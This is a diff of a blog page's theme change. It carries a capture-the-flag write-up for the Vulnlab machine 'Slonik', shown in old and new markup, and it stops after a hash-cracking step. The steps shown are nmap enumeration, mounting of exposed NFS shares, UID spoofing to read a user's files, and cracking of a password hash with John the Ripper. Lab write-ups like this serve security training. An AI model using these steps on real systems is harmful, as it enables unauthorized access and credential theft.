@@ -1,12 +1,12 @@
 <!DOCTYPE html>
-<html lang="en" data-appearance="auto" data-view="list">
+<html lang="en" data-appearance="auto">
 
 <head>
   <meta charset="utf-8">
   <meta name="viewport" content="width=device-width, initial-scale=1, viewport-fit=cover">
   <title>Slonik - Vulnlab · serioton</title>
   <meta name="color-scheme" content="light dark">
-  <meta name="theme-color" content="#f4f6fa">
+  <meta name="theme-color" content="#fafafa">
   <link rel="canonical" href="https://seriotonctf.github.io/Slonik-Vulnlab/">
   <meta name="google-site-verification" content="LRXlb96eJZdorgjhDUO6FwmpjXL9noPqs730qA_anbg">
   
@@ -38,27 +38,22 @@
     (function () {
       var d = document.documentElement, s = null;
       d.classList.add('js');
-      try { s = localStorage.getItem('morpho-appearance'); } catch (e) {}
+      try { s = localStorage.getItem('sumi-appearance') || localStorage.getItem('morpho-appearance'); } catch (e) {}
       var a = s || d.getAttribute('data-appearance');
       var dark = a === 'dark' || (a === 'auto' && matchMedia('(prefers-color-scheme: dark)').matches);
-      var v = null;
-      
       d.setAttribute('data-appearance', a);
       d.setAttribute('data-theme', dark ? 'dark' : 'light');
-      if (dark) document.querySelector('meta[name="theme-color"]').content = '#0a0e18';
-      
+      if (dark) document.querySelector('meta[name="theme-color"]').content = '#151617';
     })();
   </script>
-  <link rel="preload" as="font" type="font/woff2" crossorigin href="/fonts/bricolage-grotesque-latin.woff2">
   <link rel="preload" as="font" type="font/woff2" crossorigin href="/fonts/ibm-plex-sans-latin.woff2">
+  <link rel="preload" as="font" type="font/woff2" crossorigin href="/fonts/jetbrains-mono-latin.woff2">
   
-<link rel="stylesheet" href="/css/morpho.css">
+<link rel="stylesheet" href="/css/sumi.css">
 
   <style>
-    :root { --accent: #2547d0; }
-    [data-theme="dark"] { --accent: #7d95ff; }
     
-    :root { --font-prose: "IBM Plex Sans", ui-sans-serif, system-ui, -apple-system, "Segoe UI", sans-serif; }
+    
     @view-transition { navigation: auto; }
   </style>
   <link rel="apple-touch-icon" href="/img/cat-icon-touch.png">
@@ -67,45 +62,25 @@
 
 
 
+  <script type="speculationrules">{"prefetch":[{"where":{"and":[{"href_matches":"/*"},{"not":{"href_matches":"/*.*"}}]},"eagerness":"moderate"}]}</script>
 <meta name="generator" content="Hexo 6.3.0"><script defer src="https://cloud.umami.is/script.js" data-website-id="d3055fdb-ca5d-4cda-9e97-594c34c16316" data-domains="seriotonctf.github.io"></script></head>
 
-<body class="is-post body-plex">
+<body class="is-post">
   <a class="skip-link" href="#main">Skip to content</a>
   <header class="site-header" data-header>
-  <div class="header-inner">
+  <div class="wrap header-inner">
     <a class="brand" href="/" aria-label="serioton">
       
-<svg class="wing-mark" viewBox="0 0 32 32" width="28" height="28" aria-hidden="true">
-  <defs>
-    <linearGradient id="wing-sheen-h" x1="0" y1="0" x2="1" y2="1">
-      <stop offset="0" stop-color="var(--sheen-a)"/>
-      <stop offset=".55" stop-color="var(--sheen-b)"/>
-      <stop offset="1" stop-color="var(--sheen-c)"/>
-    </linearGradient>
-  </defs>
-  <g fill="url(#wing-sheen-h)">
-    <path d="M15.2 14.6C12.4 6.8 6.4 2.9 3.4 4.6 0.6 6.2 2.2 12.6 8.6 14.9c2.1.8 4.3 1 6.6.9z"/>
-    <path d="M16.8 14.6c2.8-7.8 8.8-11.7 11.8-10 2.8 1.6 1.2 8-5.2 10.3-2.1.8-4.3 1-6.6.9z"/>
-    <path d="M15.2 17.2c-4.6-.4-8.6 1.2-9.6 4.4-.9 3 1.4 5.6 4.3 4.6 2.8-1 4.6-4.6 5.3-9z"/>
-    <path d="M16.8 17.2c4.6-.4 8.6 1.2 9.6 4.4.9 3-1.4 5.6-4.3 4.6-2.8-1-4.6-4.6-5.3-9z"/>
-  </g>
-  <rect x="15.35" y="10.5" width="1.3" height="15" rx=".65" fill="var(--ink)"/>
-</svg>
-
       <span class="brand-name">serioton</span>
     </a>
     <nav class="site-nav" aria-label="Primary" data-nav>
       <ul>
         
-          <li><a href="/">Home</a></li>
+          <li><a href="/">Posts</a></li>
         
           <li><a href="/categories/cheatsheet/">Cheatsheets</a></li>
         
-          <li><a href="/archives/">Archives</a></li>
-        
           <li><a href="/tags/">Tags</a></li>
-        
-          <li><a href="/categories/">Categories</a></li>
         
           <li><a href="/about/">About</a></li>
         
@@ -113,10 +88,8 @@
     </nav>
     <div class="header-actions">
       
-      <button class="search-trigger" type="button" data-search-open>
+      <button class="icon-btn" type="button" data-search-open aria-keyshortcuts="/" aria-label="Search" title="Search ( / )">
         <svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true" focusable="false"><path d="m21 21-4.34-4.34" /><circle cx="11" cy="11" r="8" /></svg>
-        <span class="search-trigger-label">Search</span>
-        <kbd class="search-trigger-kbd" data-mod-key aria-hidden="true">Ctrl K</kbd>
       </button>
       
       <button class="icon-btn appearance-btn" type="button" data-appearance-toggle
@@ -131,261 +104,473 @@
       </button>
     </div>
   </div>
-  <div class="read-progress" data-progress aria-hidden="true"></div>
 </header>
 
   <main id="main" class="main" tabindex="-1">
     
-    
-<article class="post" style="--h: 307">
+<article class="wrap post has-toc">
   <header class="post-head">
-    <div class="post-wash" aria-hidden="true"></div>
-    <div class="wrap post-head-inner">
-      
-        <nav class="crumbs" aria-label="Category">
-          <a style="--cat-l:#2f5bd3;--cat-d:#8aa8ff" href="/categories/writeups/">writeups</a>
-        </nav>
-      
-      <h1 class="post-title">Slonik - Vulnlab</h1>
-      
-      
+    <h1>Slonik - Vulnlab</h1>
+    
 <ul class="post-meta">
+  <li><a href="/categories/writeups/">Writeups</a></li>
   <li><time datetime="2023-11-02T15:15:10.000Z">Nov 2, 2023</time></li>
-  <li class="meta-updated">Updated <time datetime="2025-06-09T16:41:18.000Z">Jun 9, 2025</time></li>
+  <li>Updated <time datetime="2025-06-09T16:41:18.000Z">Jun 9, 2025</time></li>
   <li>3 min read</li>
-  <li class="meta-words">690 words</li>
 </ul>
 
-      
-    </div>
+    
+    
   </header>
 
-  <div class="wrap post-grid">
-    <div class="post-main">
-      <div class="prose" data-prose
-           data-copy="Copy" data-copied="Copied"
-           data-expand="Show all {n} lines" data-collapse="Collapse"
-           data-fold="30"
-           data-code-copy="1"
-           data-lightbox="1">
-        <p>Slonik is a medium Linux machine from Vulnlab created by xct. It involves getting foothold through PostgreSQL and escalating privilege by exploiting a custom backup script.</p>
+  <div class="post-main">
+    <div class="prose" data-prose
+         data-copied="Copied" data-collapse="Collapse"
+         data-lightbox="1">
+      <p>Slonik is a medium Linux machine from Vulnlab created by xct. It involves getting foothold through PostgreSQL and escalating privilege by exploiting a custom backup script.</p>
 <h2 id="Enumeration"><a href="#Enumeration" class="headerlink" title="Enumeration"></a>Enumeration</h2><h3 id="NMAP"><a href="#NMAP" class="headerlink" title="NMAP"></a>NMAP</h3><p>As always, we start with a standard nmap scan</p>
-<figure class="highlight plaintext is-terminal is-folded" style="--fold-lines:30"><div class="code-bar"><span class="code-lang">Terminal</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line is-cmd"><span class="m-prompt">➜  </span>sudo nmap -sC -sV --min-rate=5000 10.10.93.116 | tee nmap.txt</span><br><span class="line is-out">[sudo] password for serioton:</span><br><span class="line is-out">Starting Nmap 7.94 ( https://nmap.org ) at 2023-10-29 14:45 EDT</span><br><span class="line is-out">Nmap scan report for 10.10.93.116</span><br><span class="line is-out">Host is up (0.19s latency).</span><br><span class="line is-out">Not shown: 997 closed tcp ports (reset)</span><br><span class="line is-out">PORT     STATE SERVICE VERSION</span><br><span class="line is-out">22/tcp   open  ssh     OpenSSH 8.9p1 Ubuntu 3ubuntu0.4 (Ubuntu Linux; protocol 2.0)</span><br><span class="line is-out">| ssh-hostkey:</span><br><span class="line is-out">|   256 2d:8d:0a:43:a7:58:20:73:6b:8c:fc:b0:d1:2f:45:07 (ECDSA)</span><br><span class="line is-out">|_  256 82:fb:90:b0:eb:ac:20:a2:53:5e:3c:7c:d3:3c:34:79 (ED25519)</span><br><span class="line is-out">111/tcp  open  rpcbind 2-4 (RPC #100000)</span><br><span class="line is-out">| rpcinfo:</span><br><span class="line is-out">|   program version    port/proto  service</span><br><span class="line is-out">|   100000  2,3,4        111/tcp   rpcbind</span><br><span class="line is-out">|   100000  2,3,4        111/udp   rpcbind</span><br><span class="line is-out">|   100000  3,4          111/tcp6  rpcbind</span><br><span class="line is-out">|   100000  3,4          111/udp6  rpcbind</span><br><span class="line is-out">|   100003  3,4         2049/tcp   nfs</span><br><span class="line is-out">|   100003  3,4         2049/tcp6  nfs</span><br><span class="line is-out">|   100005  1,2,3      41801/udp   mountd</span><br><span class="line is-out">|   100005  1,2,3      51745/tcp6  mountd</span><br><span class="line is-out">|   100005  1,2,3      58629/tcp   mountd</span><br><span class="line is-out">|   100005  1,2,3      58984/udp6  mountd</span><br><span class="line is-out">|   100021  1,3,4      35315/tcp6  nlockmgr</span><br><span class="line is-out">|   100021  1,3,4      39403/udp6  nlockmgr</span><br><span class="line is-out">|   100021  1,3,4      45943/tcp   nlockmgr</span><br><span class="line is-out">|   100021  1,3,4      54375/udp   nlockmgr</span><br><span class="line is-out">|   100024  1          37624/udp6  status</span><br><span class="line is-out">|   100024  1          38943/tcp   status</span><br><span class="line is-out">|   100024  1          40485/tcp6  status</span><br><span class="line is-out">|   100024  1          44411/udp   status</span><br><span class="line is-out">|   100227  3           2049/tcp   nfs_acl</span><br><span class="line is-out">|_  100227  3           2049/tcp6  nfs_acl</span><br><span class="line is-out">2049/tcp open  nfs_acl 3 (RPC #100227)</span><br><span class="line is-out">Service Info: OS: Linux; CPE: cpe:/o:linux:linux_kernel</span><br><span class="line is-out"></span><br><span class="line is-out">Service detection performed. Please report any incorrect results at https://nmap.org/submit/ .</span><br><span class="line is-out">Nmap done: 1 IP address (1 host up) scanned in 13.18 seconds</span><br></pre></td></tr></table></div><div class="code-expand"><button type="button" aria-expanded="false" data-expand-code data-label="Show all 39 lines">Show all 39 lines</button></div></figure>
+<figure class="highlight plaintext is-terminal is-folded" style="--fold-lines:30"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button><div class="highlight-scroll"><pre><span class="is-cmd"><span class="m-prompt">$ </span>sudo nmap -sC -sV --min-rate=5000 10.10.93.116 | tee nmap.txt</span>
+[sudo] password for serioton:
+Starting Nmap 7.94 ( https://nmap.org ) at 2023-10-29 14:45 EDT
+Nmap scan report for 10.10.93.116
+Host is up (0.19s latency).
+Not shown: 997 closed tcp ports (reset)
+PORT     STATE SERVICE VERSION
+22/tcp   open  ssh     OpenSSH 8.9p1 Ubuntu 3ubuntu0.4 (Ubuntu Linux; protocol 2.0)
+| ssh-hostkey:
+|   256 2d:8d:0a:43:a7:58:20:73:6b:8c:fc:b0:d1:2f:45:07 (ECDSA)
+|_  256 82:fb:90:b0:eb:ac:20:a2:53:5e:3c:7c:d3:3c:34:79 (ED25519)
+111/tcp  open  rpcbind 2-4 (RPC #100000)
+| rpcinfo:
+|   program version    port/proto  service
+|   100000  2,3,4        111/tcp   rpcbind
+|   100000  2,3,4        111/udp   rpcbind
+|   100000  3,4          111/tcp6  rpcbind
+|   100000  3,4          111/udp6  rpcbind
+|   100003  3,4         2049/tcp   nfs
+|   100003  3,4         2049/tcp6  nfs
+|   100005  1,2,3      41801/udp   mountd
+|   100005  1,2,3      51745/tcp6  mountd
+|   100005  1,2,3      58629/tcp   mountd
+|   100005  1,2,3      58984/udp6  mountd
+|   100021  1,3,4      35315/tcp6  nlockmgr
+|   100021  1,3,4      39403/udp6  nlockmgr
+|   100021  1,3,4      45943/tcp   nlockmgr
+|   100021  1,3,4      54375/udp   nlockmgr
+|   100024  1          37624/udp6  status
+|   100024  1          38943/tcp   status
+|   100024  1          40485/tcp6  status
+|   100024  1          44411/udp   status
+|   100227  3           2049/tcp   nfs_acl
+|_  100227  3           2049/tcp6  nfs_acl
+2049/tcp open  nfs_acl 3 (RPC #100227)
+Service Info: OS: Linux; CPE: cpe:/o:linux:linux_kernel
+
+Service detection performed. Please report any incorrect results at https://nmap.org/submit/ .
+Nmap done: 1 IP address (1 host up) scanned in 13.18 seconds</pre></div><div class="code-expand"><button type="button" aria-expanded="false" data-expand-code data-label="Show all 39 lines">Show all 39 lines</button></div></figure>
 
 <p>From the Nmap scan we can see that we have ssh and nfs ports open</p>
 <h3 id="NFS"><a href="#NFS" class="headerlink" title="NFS"></a>NFS</h3><p>We can look for NFS shares using this command</p>
-<figure class="highlight plaintext is-terminal"><div class="code-bar"><span class="code-lang">Terminal</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line is-cmd"><span class="m-prompt">➜  </span>current nmap -p 111 --script=nfs-ls,nfs-statfs,nfs-showmount 10.10.93.116 -Pn</span><br><span class="line is-out"></span><br><span class="line is-out">Starting Nmap 7.94 ( https://nmap.org ) at 2023-10-29 15:09 EDT</span><br><span class="line is-out">Nmap scan report for 10.10.93.116</span><br><span class="line is-out">Host is up (0.070s latency).</span><br><span class="line is-out"></span><br><span class="line is-out">PORT    STATE SERVICE</span><br><span class="line is-out">111/tcp open  rpcbind</span><br><span class="line is-out">| nfs-showmount:</span><br><span class="line is-out">|   /var/backups *</span><br><span class="line is-out">|_  /home *</span><br><span class="line is-out"></span><br><span class="line is-out">Nmap done: 1 IP address (1 host up) scanned in 1.82 seconds</span><br></pre></td></tr></table></div></figure>
+<figure class="highlight plaintext is-terminal"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button><div class="highlight-scroll"><pre><span class="is-cmd"><span class="m-prompt">$ </span>nmap -p 111 --script=nfs-ls,nfs-statfs,nfs-showmount 10.10.93.116 -Pn</span>
+
+Starting Nmap 7.94 ( https://nmap.org ) at 2023-10-29 15:09 EDT
+Nmap scan report for 10.10.93.116
+Host is up (0.070s latency).
+
+PORT    STATE SERVICE
+111/tcp open  rpcbind
+| nfs-showmount:
+|   /var/backups *
+|_  /home *
+
+Nmap done: 1 IP address (1 host up) scanned in 1.82 seconds</pre></div></figure>
 
 <p>As you can see, there are two shares: <code class="nb">backups</code> and <code class="nb">home</code>. Let’s mount them</p>
-<figure class="highlight plaintext"><div class="code-bar"><span class="code-lang">Text</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line">mkdir extract</span><br><span class="line">sudo mount -t nfs 10.10.93.116: ./extract</span><br></pre></td></tr></table></div></figure>
+<figure class="highlight plaintext"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button><div class="highlight-scroll"><pre>mkdir extract
+sudo mount -t nfs 10.10.93.116: ./extract</pre></div></figure>
 
 <p>The home directory looks interesting but we can’t access it since it is owned by the user <code class="nb">1337</code></p>
-<figure class="highlight plaintext is-terminal"><div class="code-bar"><span class="code-lang">Terminal</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line is-cmd"><span class="m-prompt">➜  </span>cd extract</span><br><span class="line is-cmd"><span class="m-prompt">➜  </span>ls -lah</span><br><span class="line is-out">total 16K</span><br><span class="line is-out">drwxr-xr-x 19 root     root     4.0K Oct 31 06:05 .</span><br><span class="line is-out">drwxr-xr-x  5 serioton serioton 4.0K Oct 31 06:06 ..</span><br><span class="line is-out">drwxr-xr-x  3 root     root     4.0K Oct 24 09:03 home</span><br><span class="line is-out">drwxr-xr-x 13 root     root     4.0K Sep 18 22:21 var</span><br><span class="line is-cmd"><span class="m-prompt">➜  </span>cd home</span><br><span class="line is-cmd"><span class="m-prompt">➜  </span>ls -lah</span><br><span class="line is-out">total 12K</span><br><span class="line is-out">drwxr-xr-x  3 root root 4.0K Oct 24 09:03 .</span><br><span class="line is-out">drwxr-xr-x 19 root root 4.0K Oct 31 06:05 ..</span><br><span class="line is-out">drwxr-x---  5 1337 1337 4.0K Oct 24 09:05 service</span><br><span class="line is-cmd"><span class="m-prompt">➜  </span>cd service</span><br><span class="line is-out">cd: permission denied: service</span><br></pre></td></tr></table></div></figure>
+<figure class="highlight plaintext is-terminal"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button><div class="highlight-scroll"><pre><span class="is-cmd"><span class="m-prompt">$ </span>cd extract</span>
+<span class="is-cmd"><span class="m-prompt">$ </span>ls -lah</span>
+total 16K
+drwxr-xr-x 19 root     root     4.0K Oct 31 06:05 .
+drwxr-xr-x  5 serioton serioton 4.0K Oct 31 06:06 ..
+drwxr-xr-x  3 root     root     4.0K Oct 24 09:03 home
+drwxr-xr-x 13 root     root     4.0K Sep 18 22:21 var
+<span class="is-cmd"><span class="m-prompt">$ </span>cd home</span>
+<span class="is-cmd"><span class="m-prompt">$ </span>ls -lah</span>
+total 12K
+drwxr-xr-x  3 root root 4.0K Oct 24 09:03 .
+drwxr-xr-x 19 root root 4.0K Oct 31 06:05 ..
+drwxr-x---  5 1337 1337 4.0K Oct 24 09:05 service
+<span class="is-cmd"><span class="m-prompt">$ </span>cd service</span>
+cd: permission denied: service</pre></div></figure>
 
 <p>We need to create a user called <code class="nb">1337</code> and assign it the UID <code class="nb">1337</code>, aligning our permissions with those required for access.</p>
-<figure class="highlight plaintext is-terminal"><div class="code-bar"><span class="code-lang">Terminal</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line is-cmd"><span class="m-prompt">➜  </span>sudo usermod -u 1337 1337</span><br><span class="line is-cmd"><span class="m-prompt">➜  </span>sudo su 1337</span><br></pre></td></tr></table></div></figure>
+<figure class="highlight plaintext is-terminal"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button><div class="highlight-scroll"><pre><span class="is-cmd"><span class="m-prompt">$ </span>sudo usermod -u 1337 1337</span>
+<span class="is-cmd"><span class="m-prompt">$ </span>sudo su 1337</span></pre></div></figure>
 
 <p>Now we have access to the directory </p>
-<figure class="highlight plaintext is-terminal"><div class="code-bar"><span class="code-lang">Terminal</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line is-cmd"><span class="m-prompt">$ </span>bash</span><br><span class="line is-cmd"><span class="m-prompt">1337@eternal:/home/serioton/vulnlab/slonik/extract/home$ </span>ls -lah</span><br><span class="line is-out">total 12K</span><br><span class="line is-out">drwxr-xr-x  3 root root 4.0K Oct 24 09:03 .</span><br><span class="line is-out">drwxr-xr-x 19 root root 4.0K Oct 29 14:45 ..</span><br><span class="line is-out">drwxr-x---  5 1337 1337 4.0K Oct 24 09:05 service</span><br><span class="line is-cmd"><span class="m-prompt">1337@eternal:/home/serioton/vulnlab/slonik/extract/home$ </span>cd service/</span><br><span class="line is-cmd"><span class="m-prompt">1337@eternal:/home/serioton/vulnlab/slonik/extract/home/service$ </span>ls -lah</span><br><span class="line is-out">total 40K</span><br><span class="line is-out">drwxr-x--- 5 1337 1337 4.0K Oct 24 09:05 .</span><br><span class="line is-out">drwxr-xr-x 3 root root 4.0K Oct 24 09:03 ..</span><br><span class="line is-out">-rw-rw-r-- 1 1337 1337   90 Oct 24 09:04 .bash_history</span><br><span class="line is-out">-rw-r--r-- 1 1337 1337  220 Oct 24 02:08 .bash_logout</span><br><span class="line is-out">-rw-r--r-- 1 1337 1337 3.7K Oct 24 02:08 .bashrc</span><br><span class="line is-out">drwx------ 2 1337 1337 4.0K Oct 24 02:54 .cache</span><br><span class="line is-out">drwxrwxr-x 3 1337 1337 4.0K Oct 24 02:15 .local</span><br><span class="line is-out">-rw-r--r-- 1 1337 1337  807 Oct 24 02:08 .profile</span><br><span class="line is-out">-rw------- 1 1337 1337  326 Oct 24 02:17 .psql_history</span><br><span class="line is-out">drwxrwxr-x 2 1337 1337 4.0K Oct 24 02:56 .ssh</span><br></pre></td></tr></table></div></figure>
+<figure class="highlight plaintext is-terminal"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button><div class="highlight-scroll"><pre><span class="is-cmd"><span class="m-prompt">$ </span>bash</span>
+<span class="is-cmd"><span class="m-prompt">1337@eternal:/home/serioton/vulnlab/slonik/extract/home$ </span>ls -lah</span>
+total 12K
+drwxr-xr-x  3 root root 4.0K Oct 24 09:03 .
+drwxr-xr-x 19 root root 4.0K Oct 29 14:45 ..
+drwxr-x---  5 1337 1337 4.0K Oct 24 09:05 service
+<span class="is-cmd"><span class="m-prompt">1337@eternal:/home/serioton/vulnlab/slonik/extract/home$ </span>cd service/</span>
+<span class="is-cmd"><span class="m-prompt">1337@eternal:/home/serioton/vulnlab/slonik/extract/home/service$ </span>ls -lah</span>
+total 40K
+drwxr-x--- 5 1337 1337 4.0K Oct 24 09:05 .
+drwxr-xr-x 3 root root 4.0K Oct 24 09:03 ..
+-rw-rw-r-- 1 1337 1337   90 Oct 24 09:04 .bash_history
+-rw-r--r-- 1 1337 1337  220 Oct 24 02:08 .bash_logout
+-rw-r--r-- 1 1337 1337 3.7K Oct 24 02:08 .bashrc
+drwx------ 2 1337 1337 4.0K Oct 24 02:54 .cache
+drwxrwxr-x 3 1337 1337 4.0K Oct 24 02:15 .local
+-rw-r--r-- 1 1337 1337  807 Oct 24 02:08 .profile
+-rw------- 1 1337 1337  326 Oct 24 02:17 .psql_history
+drwxrwxr-x 2 1337 1337 4.0K Oct 24 02:56 .ssh</pre></div></figure>
 
 <p>There are some interesting files, such as <code class="nb">.psql_history</code> and <code class="nb">.bash_history</code>. Let’s start by examining the <code class="nb">.psql_history</code> file</p>
 <p>The <code class="nb">users</code> table looks interesting</p>
-<figure class="highlight plaintext is-terminal"><div class="code-bar"><span class="code-lang">Terminal</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line is-cmd"><span class="m-prompt">1337@eternal:/home/serioton/vulnlab/slonik/extract/home/service$ </span>cat .psql_history</span><br><span class="line is-out">CREATE DATABASE service;</span><br><span class="line is-out">\c service;</span><br><span class="line is-out">CREATE TABLE users ( id SERIAL PRIMARY KEY, username VARCHAR(255) NOT NULL, password VARCHAR(255) NOT NULL, description TEXT);</span><br><span class="line is-out">INSERT INTO users (username, password, description)VALUES (&#x27;service&#x27;, &#x27;&lt;REDACTED&gt;&#x27;WHERE&#x27;, network access account&#x27;);</span><br><span class="line is-out">select * from users;</span><br><span class="line is-out">\q</span><br></pre></td></tr></table></div></figure>
+<figure class="highlight plaintext is-terminal"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button><div class="highlight-scroll"><pre><span class="is-cmd"><span class="m-prompt">1337@eternal:/home/serioton/vulnlab/slonik/extract/home/service$ </span>cat .psql_history</span>
+CREATE DATABASE service;
+\c service;
+CREATE TABLE users ( id SERIAL PRIMARY KEY, username VARCHAR(255) NOT NULL, password VARCHAR(255) NOT NULL, description TEXT);
+INSERT INTO users (username, password, description)VALUES (&#x27;service&#x27;, &#x27;&lt;REDACTED&gt;&#x27;WHERE&#x27;, network access account&#x27;);
+select * from users;
+\q</pre></div></figure>
 <p>We obtained the hash of the service user. Let’s crack it with john</p>
-<figure class="highlight plaintext is-terminal"><div class="code-bar"><span class="code-lang">Terminal</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line is-cmd"><span class="m-prompt">➜  </span>j hash --format=Raw-MD5</span><br><span class="line is-out">Using default input encoding: UTF-8</span><br><span class="line is-out">Loaded 1 password hash (Raw-MD5 [MD5 256/256 AVX2 8x3])</span><br><span class="line is-out">Warning: no OpenMP support for this hash type, consider --fork=4</span><br><span class="line is-out">Press &#x27;q&#x27; or Ctrl-C to abort, almost any other key for status</span><br><span class="line is-out">&lt;REDACTED&gt;          (?)</span><br><span class="line is-out">1g 0:00:00:00 DONE (2023-10-29 15:26) 100.0g/s 921600p/s 921600c/s 921600C/s fucklife..sassy123</span><br><span class="line is-out">Use the &quot;--show --format=Raw-MD5&quot; options to display all of the cracked passwords reliably</span><br><span class="line is-out">Session completed.</span><br></pre></td></tr></table></div></figure>
